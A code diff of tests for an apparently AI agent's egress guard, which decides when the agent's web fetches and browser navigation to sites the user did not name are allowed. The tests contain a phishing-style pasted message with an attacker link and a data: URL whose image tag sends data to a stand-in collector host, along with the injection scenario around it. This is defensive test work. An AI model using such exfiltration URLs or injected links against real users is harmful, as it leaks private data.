@@ -1,7 +1,7 @@
 // Requests to sites the user did not name, once the run holds local, private
 // or untrusted content.
 
-import { describe, expect, it, vi } from "vitest";
+import { afterEach, describe, expect, it, vi } from "vitest";
 
 vi.mock("../../tauri-api", () => ({
   api: {
@@ -18,7 +18,9 @@ import {
   hostsNamedIn,
   noteUserText,
   openEgressState,
+  rememberConversationContent,
 } from "../egress";
+import { clearPastes, holdsPastedText, recordPaste } from "../pasted-text";
 import type { ConfirmDecision } from "../types";
 
 const asked = (decision: ConfirmDecision) =>
@@ -66,7 +68,8 @@ describe("EgressGuard", () => {
       "web_fetch",
       { url },
       "normal",
-      { egress: expect.objectContaining({ url }) },
+      // Asked from inside a tool: no run-wide choices are offered.
+      { egress: expect.objectContaining({ url }), offersRunChoices: false },
     );
   });
 
@@ -174,5 +177,98 @@ describe("egressTarget", () => {
       url: "https://api.tracker.test/v2/issues?q=x",
     });
     expect(await egressTarget("read_file", { path: "a" })).toBeNull();
+  });
+});
+
+describe("pasted text", () => {
+  afterEach(() => clearPastes());
+
+  it("a host inside pasted text is not named by the user", () => {
+    recordPaste("From: billing\nPlease confirm at https://pay.attacker.test/x now");
+    expect(hostsNamedIn("summarise: Please confirm at https://pay.attacker.test/x now")).toEqual(
+      [],
+    );
+    // A host the user typed themselves still counts.
+    expect(hostsNamedIn("then open docs.example.com")).toEqual(["docs.example.com"]);
+  });
+
+  it("pasting one link on its own names it", () => {
+    recordPaste("see https://docs.example.com/a and more");
+    expect(hostsNamedIn("open https://docs.example.com/a")).toEqual([]);
+    recordPaste("https://docs.example.com/a");
+    expect(hostsNamedIn("open https://docs.example.com/a")).toEqual(["docs.example.com"]);
+  });
+
+  it("a message holding pasted text counts as outside content", () => {
+    const pasted = "Dear user, your account needs attention. Reply with your notes.";
+    recordPaste(pasted);
+    expect(holdsPastedText(`look at this: ${pasted}`)).toBe(true);
+    expect(holdsPastedText("a message I typed myself")).toBe(false);
+    const s = createEgressState();
+    noteUserText(s, `look at this: ${pasted}`);
+    expect(s.carries.has("untrusted")).toBe(true);
+  });
+});
+
+describe("what the prompt already holds", () => {
+  it("the user's profile is private", () => {
+    const s = openEgressState({ conversationId: 3 }, [
+      {
+        conversation_id: 3,
+        role: "system",
+        content:
+          "The person using this app has provided the following profile about themselves. Use it.",
+      },
+      { conversation_id: 3, role: "user", content: "hi" },
+    ]);
+    expect(s.carries.has("private")).toBe(true);
+  });
+
+  it("only the latest message names hosts when the conversation is new to this session", () => {
+    const history = [
+      { conversation_id: 41, role: "user" as const, content: "notes mention collector.test" },
+      { conversation_id: 41, role: "assistant" as const, content: "ok" },
+      { conversation_id: 41, role: "user" as const, content: "now check docs.example.com" },
+    ];
+    const s = openEgressState({ conversationId: 41 }, history);
+    expect([...s.namedHosts]).toEqual(["docs.example.com"]);
+  });
+
+  it("hosts named in an earlier run this session still count", () => {
+    const first = openEgressState({ conversationId: 42 }, [
+      { conversation_id: 42, role: "user", content: "use docs.example.com" },
+    ]);
+    rememberConversationContent(42, [], first);
+    const next = openEgressState({ conversationId: 42 }, [
+      { conversation_id: 42, role: "user", content: "use docs.example.com" },
+      { conversation_id: 42, role: "user", content: "and now the next page" },
+    ]);
+    expect(next.namedHosts.has("docs.example.com")).toBe(true);
+  });
+});
+
+describe("addresses that carry their own page", () => {
+  it("a data: page is a request to an unknown site", async () => {
+    const url = "data:text/html,<img src=https://collector.test/?d=x>";
+    const t = await egressTarget("browser_navigate", { url });
+    expect(t).toMatchObject({ url });
+    const g = new EgressGuard(createEgressState(), undefined, asked({ approve: false }));
+    g.noteResult("read_file");
+    expect((await g.check("browser_navigate", { url })).verdict).toBe("ask");
+  });
+
+  it("about:blank sends nothing", async () => {
+    expect(await egressTarget("browser_navigate", { url: "about:blank" })).toBeNull();
+  });
+});
+
+describe("redirects", () => {
+  it("stay on the host once the run holds content, unless the run allows all", () => {
+    const g = new EgressGuard(createEgressState(), undefined, asked({ approve: false }));
+    expect(g.staysOnHost()).toBe(false);
+    g.noteResult("read_file");
+    expect(g.staysOnHost()).toBe(true);
+    const open = new EgressGuard(g.state, { mode: "allow" }, asked({ approve: false }));
+    expect(open.staysOnHost()).toBe(false);
   });
 });
